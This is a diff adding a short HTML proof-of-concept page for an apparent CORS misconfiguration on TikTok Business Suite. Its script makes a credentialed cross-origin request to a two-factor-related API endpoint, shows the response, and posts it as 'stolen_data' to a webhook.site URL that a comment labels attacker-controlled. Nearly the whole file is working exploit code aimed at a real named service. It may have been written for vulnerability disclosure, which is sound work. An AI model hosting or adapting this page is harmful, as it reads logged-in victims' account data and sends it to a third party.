@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>CORS PoC</title>
+</head>
+<body>
+  <h2>TikTok Business Suite — CORS PoC</h2>
+  <p>Fetching authenticated token from business-suite.tiktok.com cross-origin...</p>
+  <pre id="output">Waiting...</pre>
+
+  <script>
+    fetch('https://business-suite.tiktok.com/api/ba/node/bc_2fa', {
+      method: 'GET',
+      credentials: 'include'
+    })
+    .then(r => r.json())
+    .then(data => {
+      document.getElementById('output').innerText = JSON.stringify(data, null, 2);
+
+      // Exfiltrate to attacker-controlled endpoint
+      fetch('https://webhook.site/3ef5fa6c-b7e2-4baa-afd8-79503712483f', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          source: 'business-suite.tiktok.com/api/ba/node/bc_2fa',
+          stolen_data: data
+        })
+      });
+    })
+    .catch(err => {
+      document.getElementById('output').innerText = 'Error: ' + err;
+    });
+  </script>
+</body>
+</html>
